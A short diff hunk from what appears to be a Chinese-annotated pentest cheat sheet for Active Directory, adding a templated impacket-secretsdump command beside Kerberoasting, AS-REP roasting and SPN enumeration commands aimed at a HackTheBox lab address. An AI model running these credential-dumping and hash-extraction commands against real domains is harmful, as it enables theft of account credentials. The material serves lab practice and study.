@@ -1818,6 +1818,8 @@ impacket-GetUserSPNs $DOMAIN/$USER:"$PASS" -dc-ip $IP -request
 impacket-GetUserSPNs $DOMAIN/$USER:"$PASS" -dc-ip $IP -request > kerberoast.txt    得到：$krb5tgs$23$...
 
 impacket-secretsdump htb/john@10.129.69.159
+impacket-secretsdump $DOMAIN/$USER@$IP
+
 
 Get-NetUser -SPN         #查询域内所有绑定了 `ServicePrincipalName (SPN)` 的域用户账号
 impacket-GetNPUsers htb.local/ -dc-ip 10.129.69.159 -usersfile users.txt -no-pass
